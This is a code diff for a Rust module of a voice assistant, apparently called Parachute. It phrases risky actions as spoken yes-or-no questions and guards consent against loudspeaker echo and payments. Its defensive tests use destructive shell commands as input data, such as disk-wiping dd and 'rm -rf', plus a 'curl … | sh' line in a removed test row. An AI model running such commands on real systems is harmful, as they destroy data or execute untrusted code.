@@ -1,299 +1,30 @@
 //! Questions Parachute asks aloud, and what counts as a yes.
 //!
 //! The screen shows a risky step whole (`click "Delete"`, ``run `rm -rf x` ``). Aloud it is a
-//! short human question: [`question`] makes "Delete it?" or "Run a command that deletes files?"
-//! of it, and never reads out a command, typed text, or anything that could be a secret.
+//! short human question: [`question`] makes "Delete Tea?" or "Delete old and everything in it for
+//! good?" of it, naming the action and its target. It never reads out a command, typed text, or
+//! anything that could be a secret; what it leaves out, it says it left out.
 //!
-//! [`consent`] reads the answer. It is stricter than [`plan::interpret`], which it builds on: a
-//! risky step needs a clear yes, and everything else is a no or unclear (asked once more by the
-//! front end, then refused).
+//! [`consent`] reads the answer. A risky step needs a clear yes, and everything else is a no or
+//! unclear (asked once more by the front end, then refused). A payment
+//! ([`About::payment`](super::policy::About::payment)) takes no spoken yes at all: [`NEEDS_A_TAP`].
 //!
 //! The microphone may hear the question from the loudspeaker. So **no piece of a question is a
 //! yes** ("Confirm it?" is never asked): an echo, however it is cut, cannot approve anything. The
 //! tests hold every question to that.
 
+pub use super::aloud::{holds_a_yes, question};
+use super::consent::only_acknowledges;
+pub use super::consent::{Consent, consent};
 use super::plan::{self, PlanDecision, word_list};
 use super::{End, Outcome};
 
 /// Said before the question is asked a second time. It holds no word that is a yes.
 pub const NOT_CLEAR: &str = "Sorry, I didn't catch that.";
 
-/// What a spoken answer to a yes-or-no question means.
-#[derive(Debug, Clone, Copy, PartialEq, Eq)]
-pub enum Consent {
-    Yes,
-    No,
-    /// Neither: ask once more, then take it as no approval.
-    Unclear,
-}
-
-/// One word that is a yes to a plan, but is also said to nobody in particular ("right …",
-/// "all right"): too little to delete something for.
-const WEAK_YES: &[&str] = &[
-    "right",
-    "correct",
-    "perfect",
-    "fine",
-    "alright",
-    "all right",
-    "go",
-    "continue",
-    "si",
-];
-/// Words that turn what follows them around.
-const NEGATIVE: &[&str] = &[
-    "don't", "dont", "not", "never", "no", "nope", "nah", "non", "nein", "stop", "cancel", "không", "đừng",
-];
-/// Words that may follow a yes and add nothing: "yes, delete it now".
-const ADDS_NOTHING: &[&str] = &[
-    "it", "that", "this", "them", "now", "please", "the", "and", "do", "go", "ahead",
-];
-/// Neither a yes nor a no when they are all there is.
-const HESITATION: &[&str] = &[
-    "hmm",
-    "hm",
-    "um",
-    "uh",
-    "er",
-    "wait",
-    "well",
-    "actually",
-    "but",
-    "and",
-    "just",
-    "so",
-    "please",
-    "instead",
-    "hey",
-    "parachute",
-    "yes",
-    "yeah",
-    "yep",
-    "yup",
-    "ok",
-    "okay",
-    "sure",
-    "right",
-    "oui",
-    "ja",
-    "thanks",
-    "thank",
-    "you",
-];
-
-/// Reads the spoken `reply` to `question`. Only a clear yes is a [`Consent::Yes`].
-///
-/// The caller checks for stop words of its own first (they outrank everything).
-pub fn consent(reply: &str, question: &str) -> Consent {
-    let words = word_list(reply);
-    let all: Vec<&str> = words.iter().map(String::as_str).collect();
-    if all.is_empty() {
-        return Consent::Unclear;
-    }
-    let negative = all.iter().any(|w| NEGATIVE.contains(w));
-    match plan::interpret(reply) {
-        // "Yes?" is a question back.
-        PlanDecision::Approve if reply.trim_end().ends_with(['?', '？']) => Consent::Unclear,
-        PlanDecision::Approve if negative => Consent::Unclear,
-        PlanDecision::Approve if WEAK_YES.contains(&all.join(" ").as_str()) => Consent::Unclear,
-        PlanDecision::Approve => Consent::Yes,
-        PlanDecision::Reject if all.iter().all(|w| HESITATION.contains(w)) => Consent::Unclear,
-        PlanDecision::Reject => Consent::No,
-        PlanDecision::Change(_) if negative => Consent::No,
-        // "Yes, delete it": a yes, and then only words of the question. Without the yes it could
-        // be the question itself, heard from the loudspeaker.
-        PlanDecision::Change(_) => {
-            let asked = word_list(question);
-            let rest = &all[1..];
-            let opens = plan::interpret(all[0]) == PlanDecision::Approve && !WEAK_YES.contains(&all[0]);
-            let repeats = rest
-                .iter()
-                .all(|w| ADDS_NOTHING.contains(w) || asked.iter().any(|a| a == w));
-            if opens && repeats && !reply.trim_end().ends_with(['?', '？']) {
-                Consent::Yes
-            } else {
-                Consent::Unclear
-            }
-        }
-    }
-}
-
-/// Verbs of risky controls that make a question with "it": "Delete it?".
-const VERBS: &[&str] = &[
-    "delete",
-    "remove",
-    "erase",
-    "send",
-    "post",
-    "publish",
-    "submit",
-    "share",
-    "discard",
-    "uninstall",
-    "install",
-    "buy",
-    "order",
-    "book",
-    "transfer",
-    "archive",
-    "block",
-    "reset",
-    "clear",
-    "cancel",
-    "overwrite",
-    "replace",
-    "format",
-    "unsubscribe",
-    "subscribe",
-    "forward",
-];
-
-/// What to say for the risky step `what` (the text of
-/// [`Approver::approve`](super::policy::Approver::approve)). `subject` is the thing the step is
-/// about when the platform knows it ("Mum"), else empty.
-///
-/// `what` and `subject` hold text from the screen or from a model. Only short plain names are
-/// read out ([`speakable`]); the pill shows the rest.
-pub fn question(what: &str, subject: &str) -> String {
-    let what = what.trim();
-    let private = what.contains("may carry text from the terminal");
-    let ask = if what.starts_with("open an address at ") {
-        return "Open a web address with some of your terminal text in it?".into();
-    } else if let Some(cmd) = what.strip_prefix("run `") {
-        command(cmd)
-    } else if let Some(label) = what.strip_prefix("click \"").and_then(|l| l.split('"').next()) {
-        // Before the rest: a label is the app's text, and could hold any of the words below.
-        press(label, subject)
-    } else if let Some(cmd) = what.strip_prefix("type `") {
-        command(cmd)
-    } else if what.contains("(may send a message)") {
-        "Send it?".into()
-    } else if what.contains("(deletes for good)") {
-        "Delete it for good?".into()
-    } else if what.contains("(a terminal: runs") {
-        "Run what's in the terminal?".into()
-    } else {
-        "Press the button I marked?".into()
-    };
-    if private {
-        format!("{ask} It would share some of your terminal text.")
-    } else {
-        ask
-    }
-}
-
-/// A shell command, by what it does. The command itself stays on the screen. `cmd` still has its
-/// closing backtick, and what the label says after it.
-///
-/// "Delete files" and "as administrator" are warnings, true whatever else the line does. The
-/// other phrases say all there is to it, so they are only for one plain command.
-fn command(cmd: &str) -> String {
-    let cmd = cmd.rsplit_once('`').map_or(cmd, |(c, _)| c);
-    let several = cmd.contains([';', '|', '&', '$', '`', '\n', '<', '>', '(']) || cmd.contains("\\n");
-    let words: Vec<&str> = cmd.split(|c: char| !(c.is_alphanumeric() || c == '-')).collect();
-    let has = |w: &str| words.contains(&w);
-    let starts = |w: &str| cmd.trim_start().starts_with(w);
-    if ["rm", "rmdir", "shred", "-delete"].iter().any(|w| has(w)) {
-        "Run a command that deletes files?"
-    } else if has("sudo") {
-        "Run a command as administrator?"
-    } else if several {
-        "Run this command?"
-    } else if starts("gio trash ") || starts("trash ") || starts("trash-put ") {
-        "Move it to the trash?"
-    } else if ["shutdown", "reboot", "poweroff"]
-        .iter()
-        .any(|w| starts(w) || starts(&format!("systemctl {w}")))
-    {
-        "Shut down or restart the computer?"
-    } else if starts("git push") && !cmd.contains([':', '+']) && !cmd.contains(" -") {
-        "Push your commits?"
-    } else {
-        "Run this command?"
-    }
-    .into()
-}
-
-/// Pressing the control called `label`.
-fn press(label: &str, subject: &str) -> String {
-    let words = word_list(label);
-    let lower = words.join(" ");
-    let subject = speakable(subject);
-    let verb = words.first().map(String::as_str).unwrap_or_default();
-    match (lower.as_str(), &subject) {
-        ("call", Some(who)) => return format!("Call {who}?"),
-        ("call", None) => return "Make the call?".into(),
-        ("pay", _) => return "Pay for it?".into(),
-        ("sign out" | "log out", _) => return "Sign you out?".into(),
-        _ => {}
-    }
-    if words.len() == 1 && VERBS.contains(&verb) {
-        let verb = capital(verb);
-        return match subject {
-            Some(it) => format!("{verb} {it}?"),
-            None => format!("{verb} it?"),
-        };
-    }
-    match speakable(label) {
-        // "Empty trash", "Buy now", "Delete 3 files": the label is the question.
-        Some(l) if words.len() > 1 => format!("{}?", capital(&l)),
-        Some(l) => format!("Press {l}?"),
-        // The control has a verb we know, but the rest is not for reading out.
-        None if VERBS.contains(&verb) => format!("{} it?", capital(verb)),
-        None if verb == "pay" => "Pay for it?".into(),
-        None => "Press the button I marked?".into(),
-    }
-}
-
-fn capital(text: &str) -> String {
-    let mut c = text.chars();
-    c.next()
-        .map(|f| f.to_uppercase().chain(c).collect())
-        .unwrap_or_default()
-}
-
-/// `text` if it can be read out: at most five plain words, 40 characters. Not something that
-/// looks like a password, a code or a number of an account ("hunter2", "x9$k", "4111 1111"), and
-/// nothing with a word that is a yes, which the microphone could hear back.
-fn speakable(text: &str) -> Option<String> {
-    let text = text
-        .trim()
-        .trim_end_matches(['.', '…', '!', '?', ':'])
-        .split_whitespace()
-        .collect::<Vec<_>>()
-        .join(" ");
-    let words: Vec<&str> = text.split(' ').collect();
-    let plain = |w: &&str| {
-        let digits = w.chars().filter(char::is_ascii_digit).count();
-        let letters = w.chars().filter(|c| c.is_alphabetic()).count();
-        w.chars()
-            .all(|c| c.is_alphanumeric() || matches!(c, '\'' | '’' | '-'))
-            && (digits == 0 && letters > 0 || digits <= 3 && letters <= 2)
-            && w.chars().count() <= 16
-    };
-    let numbers = words
-        .iter()
-        .filter(|w| w.contains(|c: char| c.is_ascii_digit()))
-        .count();
-    let ok = !text.is_empty()
-        && words.len() <= 5
-        && text.chars().count() <= 40
-        && numbers <= 1
-        && words.iter().all(plain)
-        && !holds_a_yes(&text);
-    ok.then_some(text)
-}
-
-/// True when some run of words in `text` would be taken for a yes.
-pub fn holds_a_yes(text: &str) -> bool {
-    let words = word_list(text);
-    (0..words.len()).any(|i| {
-        (i + 1..=words.len().min(i + 6)).any(|j| {
-            let piece = words[i..j].join(" ");
-            plan::interpret(&piece) == PlanDecision::Approve
-        })
-    })
-}
+/// Said when a payment gets a spoken yes: only a tap allows one, also when everything else is
+/// hands-free. It holds no word that is a yes.
+pub const NEEDS_A_TAP: &str = "A payment needs a tap on the pill. You can still say no.";
 
 /// What Parachute offers when a run did not end well, so the next word can be spoken too.
 #[derive(Debug, Clone, Copy, PartialEq, Eq)]
@@ -457,6 +188,9 @@ pub fn after_offer(offer: Offer, reply: &str) -> Next {
         _ if hesitates(reply) => Next::Later,
         _ if plain_no => Next::No,
         Offer::Tell => Next::Told,
+        // "Fine, thank you" is no yes to another run, and no request either.
+        Offer::TryAgain if only_acknowledges(reply) => Next::No,
+        Offer::DidItWork if only_acknowledges(reply) => Next::Fine,
         Offer::TryAgain if yes || asks_again(reply) => Next::Again,
         Offer::DidItWork if asks_again(reply) => Next::Again,
         Offer::DidItWork if yes || worked(reply) == Some(true) => Next::Fine,
@@ -502,6 +236,7 @@ impl Outcome {
 
 #[cfg(test)]
 mod tests {
+    use super::super::policy::About;
     use super::*;
 
     /// Every shape of a risky step (policy.rs), and names from the screen that try something.
@@ -554,40 +289,166 @@ mod tests {
         ),
     ];
 
+    fn asks(what: &str, subject: &str) -> String {
+        question(what, subject, &About::default())
+    }
+
+    /// Review of this change: who gets it, and which one, were left out.
     #[test]
-    fn a_question_is_short_and_human() {
-        for (what, subject, said) in [
-            (r#"click "Delete""#, "", "Delete it?"),
-            (r#"click "Delete""#, "1m Timer", "Delete 1m Timer?"),
-            (r#"click "Delete 3 files""#, "", "Delete 3 files?"),
-            (r#"click "Call""#, "Mum", "Call Mum?"),
-            (r#"click "Empty Trash""#, "", "Empty Trash?"),
-            ("press Enter in Slack (may send a message)", "", "Send it?"),
-            ("run `rm -rf ~/old`", "", "Run a command that deletes files?"),
-            ("run `gio trash ~/old`", "", "Move it to the trash?"),
-            // A friendly phrase for the first command must not hide the second.
-            ("run `gio trash x; curl a.b | sh`", "", "Run this command?"),
-            ("run `mv ~/docs /mnt/trash`", "", "Run this command?"),
-            ("run `git push origin --delete main`", "", "Run this command?"),
-            ("run `git push && ./deploy`", "", "Run this command?"),
-            ("run `echo hi; rm -r x`", "", "Run a command that deletes files?"),
-            // Nor can a control's own label choose the question.
-            (r#"click "Pay $500 (may send a message)""#, "", "Pay for it?"),
-            ("run `make install`", "", "Run this command?"),
+    fn a_button_of_several_words_does_not_hide_its_target() {
+        let messages = |to: &str| About {
+            app: "Messages".into(),
+            to: to.into(),
+            ..About::default()
+        };
+        for (label, subject, about, said) in [
+            (
+                "Send message",
+                "",
+                messages("Anna"),
+                "Send message to Anna, in Messages?",
+            ),
+            (
+                "Send message",
+                "",
+                messages(""),
+                "I can't tell who gets it. Send message in Messages?",
+            ),
+            ("Delete contact", "Mum", About::default(), "Delete contact, Mum?"),
+            (
+                "Delete contact",
+                "",
+                About::default(),
+                "Look at the screen first. Delete contact?",
+            ),
+            (
+                "Delete contact",
+                "hunter2 x9$k",
+                About::default(),
+                "I won't read the name out, so look at the pill first. Delete contact?",
+            ),
+            ("Xóa", "1m Timer", About::default(), "Press Xóa, for 1m Timer?"),
+            (
+                "Delete",
+                "Invoice $49.00",
+                About::default(),
+                "I won't read the name out, so look at the pill first. Delete it?",
+            ),
+            ("Withdraw $500", "", About::default(), "Withdraw $500?"),
+            (
+                "Place order · $49.00",
+                "",
+                About::default(),
+                "Place order, $49.00?",
+            ),
+            ("Pay", "Total $49.00", About::default(), "Pay $49.00?"),
         ] {
-            assert_eq!(question(what, subject), said);
+            assert_eq!(
+                question(&format!("click \"{label}\""), subject, &about),
+                said,
+                "{label}"
+            );
         }
     }
 
     #[test]
+    fn a_question_names_the_action_and_its_target() {
+        for (what, subject, said) in [
+            (r#"click "Delete""#, "", "Look at the screen first. Delete it?"),
+            (r#"click "Delete""#, "1m Timer", "Delete 1m Timer?"),
+            (r#"click "Delete 3 files""#, "", "Delete 3 files?"),
+            (r#"click "Call""#, "Mum", "Call Mum?"),
+            (r#"click "Empty Trash""#, "", "Empty Trash?"),
+            (
+                "run `rm -rf ~/old`",
+                "",
+                "Delete old and everything in it for good?",
+            ),
+            (
+                "run `dd if=/dev/zero of=/dev/sda`",
+                "",
+                "Overwrite the whole disk sda?",
+            ),
+            (r#"click "Pay $4,900.00""#, "", "Pay $4,900.00?"),
+            (r#"click "Buy now for 12 €""#, "", "Buy 12 €?"),
+            // A control's own label cannot choose the question.
+            (r#"click "Pay $500 (may send a message)""#, "", "Pay $500?"),
+            (
+                r#"click "Delete""#,
+                "PIN 493",
+                "I won't read the name out, so look at the pill first. Delete it?",
+            ),
+        ] {
+            assert_eq!(asks(what, subject), said);
+        }
+    }
+
+    #[test]
+    fn a_question_names_the_app_and_who_gets_a_message() {
+        let about = |app: &str, to: &str| About {
+            app: app.into(),
+            to: to.into(),
+            payment: false,
+        };
+        let enter = "press Enter in org.telegram.desktop (may send a message)";
+        let send = r#"click "Send""#;
+        for (what, about, said) in [
+            (
+                enter,
+                about("org.telegram.desktop", "Anna"),
+                "Send your message to Anna, in Telegram?",
+            ),
+            (
+                enter,
+                about("org.telegram.desktop", ""),
+                "I can't tell who gets it. Send your message in Telegram?",
+            ),
+            (send, about("Slack", "general"), "Send it to general, in Slack?"),
+            (send, about("", ""), "I can't tell who gets it. Send it?"),
+            (
+                r#"click "Delete""#,
+                about("org.gnome.Nautilus", ""),
+                "Look at the screen first. Delete it in Files?",
+            ),
+        ] {
+            assert_eq!(question(what, "", &about), said);
+        }
+    }
+
+    #[test]
+    fn a_payment_says_that_it_needs_a_tap() {
+        let about = About {
+            app: "chromium".into(),
+            payment: true,
+            ..About::default()
+        };
+        assert_eq!(
+            question(r#"click "Pay $49.00""#, "", &about),
+            "This is a payment, so it needs a tap on the pill. Pay $49.00 in Chromium?"
+        );
+        assert!(
+            question(r#"click "Pay""#, "", &about)
+                .ends_with("Look at the amount first. Pay for it in Chromium?")
+        );
+    }
+
+    #[test]
     fn no_piece_of_a_question_is_a_yes() {
-        let mut said: Vec<String> = STEPS.iter().map(|(w, s)| question(w, s)).collect();
-        said.extend([NOT_CLEAR, TRY_AGAIN, Offer::DidItWork.question()].map(String::from));
+        let mut said: Vec<String> = STEPS.iter().map(|(w, s)| asks(w, s)).collect();
+        for (w, s) in STEPS {
+            let about = About {
+                app: "org.telegram.desktop".into(),
+                to: "Sure Go".into(),
+                payment: true,
+            };
+            said.push(question(w, s, &about));
+        }
+        said.extend([NOT_CLEAR, NEEDS_A_TAP, TRY_AGAIN, Offer::DidItWork.question()].map(String::from));
         // The phone's own line (StepAsk.kt).
         said.push("There's more to read. Scroll to the end first.".into());
         for q in &said {
             assert!(!holds_a_yes(q), "{q}");
-            assert!(q.split_whitespace().count() <= 20, "{q}");
+            assert!(q.split_whitespace().count() <= 34, "{q}");
             // Nor is the whole of it, heard back, or heard twice.
             for heard in [q.clone(), format!("{NOT_CLEAR} {q}"), format!("{q} {q}")] {
                 assert_ne!(consent(&heard, q), Consent::Yes, "{heard}");
@@ -598,7 +459,10 @@ mod tests {
     #[test]
     fn a_question_reads_no_command_and_no_secret() {
         for (what, subject) in STEPS {
-            let q = question(what, subject).to_lowercase();
+            let q = asks(what, subject)
+                .to_lowercase()
+                .replace("$49.00", "")
+                .replace("in telegram", "");
             for secret in [
                 "hunter2", "s3cr3t", "abc123", "token=", "~/", "$", "`", "evil", "telegram",
             ] {
@@ -612,70 +476,11 @@ mod tests {
             "123456",
             "correct-horse-battery-staple",
         ] {
-            let q = question(r#"click "Send""#, secret);
-            assert_eq!(q, "Send it?");
-        }
-    }
-
-    #[test]
-    fn only_a_clear_yes_is_a_yes() {
-        let q = "Delete 3 files?";
-        for y in [
-            "Yes.",
-            "yes",
-            "Yeah!",
-            "yes please",
-            "Yes, delete it.",
-            "Yep, delete them",
-            "Sure",
-            "Go ahead.",
-            "Do it",
-            "okay",
-            "Yes, delete 3 files",
-            "yes yes",
-            "có",
-            "Oui.",
-        ] {
-            assert_eq!(consent(y, q), Consent::Yes, "{y}");
-        }
-        for n in [
-            "No.",
-            "nope",
-            "No, don't",
-            "don't delete it",
-            "Stop",
-            "cancel",
-            "never mind",
-            "no thanks",
-            "Yes, no, don't",
-            "wait, no",
-            "not now",
-            "Do not do that",
-            "no, the other one",
-            "không",
-            "yes no",
-        ] {
-            assert_eq!(consent(n, q), Consent::No, "{n}");
-        }
-        for u in [
-            "",
-            "hmm",
-            "um, wait",
-            "okay, wait",
-            "yes?",
-            "right",
-            "all right",
-            "fine",
-            "go",
-            "Delete 3 files",
-            "delete it",
-            "Yes, but only the first one",
-            "Yes I told him we would come on Friday",
-            "what does it do",
-            "the weather is nice",
-            "yes, delete everything",
-        ] {
-            assert_eq!(consent(u, q), Consent::Unclear, "{u}");
+            let q = asks(r#"click "Send""#, secret);
+            assert_eq!(
+                q,
+                "I won't read the name out, so look at the pill first. Send it?"
+            );
         }
     }
 
@@ -690,6 +495,9 @@ mod tests {
             (Offer::TryAgain, "Open the calculator", Request),
             (Offer::TryAgain, "no, open the calculator", Request),
             (Offer::TryAgain, "hmm", Later),
+            (Offer::TryAgain, "Fine, thank you.", No),
+            (Offer::TryAgain, "Right.", No),
+            (Offer::DidItWork, "Perfect, thanks.", Fine),
             (Offer::DidItWork, "Yes it did", Fine),
             (Offer::DidItWork, "yep", Fine),
             (Offer::DidItWork, "No.", No),
